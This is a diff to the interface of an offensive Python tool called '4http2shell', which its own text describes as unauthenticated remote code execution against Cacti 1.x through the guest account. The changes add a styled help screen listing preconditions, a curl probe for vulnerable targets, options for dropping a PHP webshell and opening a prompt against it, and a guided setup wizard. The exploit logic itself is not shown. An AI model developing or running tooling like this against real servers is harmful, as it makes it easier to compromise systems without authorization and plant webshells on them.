@@ -418,13 +418,14 @@ class Exploit:
 
 
 # --------------------------------------------------------------------------- summary
-def summary(a: argparse.Namespace, shell_url: str, output: str) -> None:
+def summary(a: argparse.Namespace, shell_url: str, output: str, elapsed: float) -> None:
     t = Table(box=None, show_header=False, padding=(0, 2))
     t.add_column(style="dim", justify="right")
     t.add_column(style="mono", overflow="fold")
     t.add_row("target", a.base)
     t.add_row("shell", f"[bold {BRAND}]{shell_url}[/]")
     t.add_row("verify", output.splitlines()[0] if output else "-")
+    t.add_row("time", f"{elapsed:.1f}s")
 
     console.print()
     console.print(
@@ -454,20 +455,105 @@ def summary(a: argparse.Namespace, shell_url: str, output: str) -> None:
     console.print()
 
 
-def parse_args(argv: list[str]) -> argparse.Namespace:
-    p = argparse.ArgumentParser(
-        prog="4http2shell",
-        description="Unauthenticated RCE on Cacti 1.x (guest account). by thiscitze.",
-        formatter_class=argparse.RawDescriptionHelpFormatter,
-        epilog=(
-            "examples:\n"
-            "  4http2shell.py -u https://target/cacti\n"
-            "  4http2shell.py -u https://target/cacti -W /var/www/html/cacti -P /usr/bin/php8.2\n"
-            "  4http2shell.py -u http://10.0.0.5/cacti --os win -W C:/xampp/htdocs/cacti -i\n"
-            "  4http2shell.py -u https://target/cacti -A          # sql injection only\n"
-        ),
+PRECONDITIONS = [
+    ("cacti 1.x", "the chain needs settings_user, lib/html_graph.php, graph_realtime.php"),
+    ("guest account", "enabled. disabled by default since 0.8.7"),
+]
+
+SMOKE_TEST = "curl -sI https://target/cacti/graph_view.php | grep -i 'set-cookie: cacti='"
+
+EXAMPLES = [
+    ("-u <url>", "straight run, everything auto detected"),
+    ("-u <url> -W <path>", "pin the webroot"),
+    ("-u <url> --os win", "windows target"),
+    ("-u <url> -A", "injection proof only, no write"),
+    ("-u <url> -i", "land in a prompt against the shell"),
+    ("", "no argument at all starts the wizard"),
+]
+
+OPTIONS = [
+    ("-u, --url", "cacti base url, e.g. https://host/cacti"),
+    ("-W, --webroot", "filesystem path of the webroot on the target"),
+    ("--os unix|win", "target os, default unix"),
+    ("-c, --cmd", "verification command, default id / whoami"),
+    ("-g, --graph-id", "local_graph_id, auto detected"),
+    ("-l, --local-data-id", "local_data_id, resolved from the graph"),
+    ("-s, --sleep", "injection proof window, default 5s"),
+    ("-P, --php-bin", "path_php_binary to force"),
+    ("-R, --rt-cache", "realtime_cache_path to pin"),
+    ("-n, --shell-name", "dropped file name"),
+    ("-A, --stage-a", "prove the injection only"),
+    ("-k, --keep-setting", "leave preview_graphs_per_page alone"),
+    ("-i, --interactive", "prompt against the dropped shell"),
+    ("-w, --wizard", "interactive setup"),
+    ("--json", "emit a json line on success"),
+]
+
+
+def show_help() -> None:
+    pre = Table.grid(padding=(0, 2))
+    pre.add_column(style="brand", no_wrap=True)
+    pre.add_column(style="mono", overflow="fold")
+    for name, note in PRECONDITIONS:
+        pre.add_row(name, note)
+
+    console.print(
+        Panel(
+            Group(
+                pre,
+                Text(""),
+                Text.assemble(("both must hold, neither can be bypassed", DIM)),
+                Text(""),
+                Text.assemble(("check first:  ", DIM), (SMOKE_TEST, "mono")),
+            ),
+            title="[warn]preconditions[/]",
+            title_align="left",
+            box=ROUNDED,
+            border_style=WARN,
+            padding=(0, 2),
+        )
     )
-    p.add_argument("-u", "--url", dest="base", required=True, help="cacti base url, e.g. https://h/cacti")
+
+    usage = Text.assemble(
+        ("python 4http2shell.py ", "mono"),
+        ("-u ", "brand"),
+        ("<url>", "mono"),
+        (" [options]", DIM),
+    )
+    console.print(
+        Panel(usage, title="[brand]usage[/]", title_align="left", box=ROUNDED, border_style=BRAND, padding=(0, 2))
+    )
+
+    opt = Table(box=None, show_header=False, padding=(0, 2))
+    opt.add_column(style="brand", no_wrap=True)
+    opt.add_column(style="mono", overflow="fold")
+    for flag, note in OPTIONS:
+        opt.add_row(flag, note)
+    console.print(Panel(opt, title="[dim]options[/]", title_align="left", box=ROUNDED, border_style=DIM, padding=(0, 1)))
+
+    ex = Table.grid(padding=(0, 2))
+    ex.add_column(style="mono", overflow="fold")
+    ex.add_column(style="dim")
+    for cmd, note in EXAMPLES:
+        ex.add_row(cmd, note)
+    console.print(Panel(ex, title="[dim]examples[/]", title_align="left", box=ROUNDED, border_style=DIM, padding=(0, 1)))
+    console.print(Align.center(Text("thiscitze", f"bold {BRAND}")))
+    console.print()
+
+
+class HelpParser(argparse.ArgumentParser):
+    def error(self, message: str) -> None:  # noqa: D401
+        console.print()
+        console.print(Panel(Text(message, style=BAD), border_style=BAD, box=ROUNDED, padding=(0, 2)))
+        console.print(Align.center(Text.assemble(("run ", DIM), ("-h", "brand"), (" for options, or pass no argument for the wizard", DIM))))
+        console.print()
+        raise SystemExit(2)
+
+
+def parse_args(argv: list[str]) -> argparse.Namespace:
+    p = HelpParser(prog="4http2shell", add_help=False)
+    p.add_argument("-h", "--help", action="store_true")
+    p.add_argument("-u", "--url", dest="base", help="cacti base url, e.g. https://h/cacti")
     p.add_argument("-W", "--webroot", help="filesystem path of the webroot on the target")
     p.add_argument("--os", dest="os", choices=("unix", "win"), default="unix", help="target os (default unix)")
     p.add_argument("-c", "--cmd", help="verification command (default id / whoami)")
@@ -480,13 +566,80 @@ def parse_args(argv: list[str]) -> argparse.Namespace:
     p.add_argument("-A", "--stage-a", action="store_true", help="prove the sql injection only")
     p.add_argument("-k", "--keep-setting", action="store_true", help="do not restore preview_graphs_per_page")
     p.add_argument("-i", "--interactive", action="store_true", help="open a prompt against the dropped shell")
+    p.add_argument("-w", "--wizard", action="store_true", help="interactive setup")
     p.add_argument("--json", action="store_true", help="print a json result line at the end")
     return p.parse_args(argv)
 
 
+def wizard() -> argparse.Namespace:
+    console.print(Panel(Text("no arguments, quick setup", f"bold {BRAND}"), box=ROUNDED, border_style=BRAND, padding=(0, 2)))
+
+    while True:
+        base = console.input(f"[{BRAND}]target url[/] [dim](https://host/cacti)[/] [brand]❯[/] ").strip()
+        if base:
+            break
+        console.print(f"  [{BAD}]url is required[/]")
+
+    webroot = console.input(f"[{BRAND}]webroot[/] [dim](optional, empty = walk candidates)[/] [brand]❯[/] ").strip()
+    os_kind = console.input(f"[{BRAND}]target os[/] [dim](unix/win, empty = unix)[/] [brand]❯[/] ").strip().lower()
+    os_kind = "win" if os_kind.startswith("w") else "unix"
+    sleep = console.input(f"[{BRAND}]injection window[/] [dim](seconds, empty = 5)[/] [brand]❯[/] ").strip()
+    interactive = console.input(f"[{BRAND}]open a prompt after success?[/] [dim](y/N)[/] [brand]❯[/] ").strip().lower().startswith("y")
+    console.print()
+
+    return argparse.Namespace(
+        base=base,
+        webroot=webroot or None,
+        os=os_kind,
+        cmd=None,
+        graph_id=0,
+        local_data_id=0,
+        sleep=int(sleep) if sleep.isdigit() and int(sleep) > 0 else 5,
+        php_bin=None,
+        rt_cache=None,
+        shell_name="4h2s_" + "".join(random.choices(string.ascii_lowercase + string.digits, k=6)),
+        stage_a=False,
+        keep_setting=False,
+        interactive=interactive,
+        json=False,
+        help=False,
+        wizard=False,
+    )
+
+
+def target_panel(a: argparse.Namespace) -> None:
+    grid = Table.grid(padding=(0, 3))
+    grid.add_column(style="dim", justify="right")
+    grid.add_column(style="mono", overflow="fold")
+    grid.add_row("target", a.base)
+    grid.add_row("os", a.os)
+    if a.webroot:
+        grid.add_row("webroot", a.webroot)
+    grid.add_row("shell", f"{a.shell_name}.php")
+    console.print(Panel(grid, box=ROUNDED, border_style=DIM, padding=(0, 2)))
+    console.print()
+
+
 def main(argv: list[str] | None = None) -> int:
-    a = parse_args(argv if argv is not None else sys.argv[1:])
     banner()
+    started = time.perf_counter()
+
+    raw = argv if argv is not None else sys.argv[1:]
+    if not raw:
+        if console.is_terminal:
+            a = wizard()
+        else:
+            show_help()
+            return 2
+    else:
+        a = parse_args(raw)
+        if a.wizard:
+            a = wizard()
+        elif a.help or not a.base:
+            show_help()
+            return 0
+
+    target_panel(a)
 
     target = Target(a.base, a.os)
     ex = Exploit(target, a)
@@ -519,7 +672,7 @@ def main(argv: list[str] | None = None) -> int:
             )
             return 6
 
-        summary(a, shell_url, getattr(ex, "last_output", ""))
+        summary(a, shell_url, getattr(ex, "last_output", ""), time.perf_counter() - started)
         if not a.keep_setting:
             ex.reset_setting()
         if a.interactive:
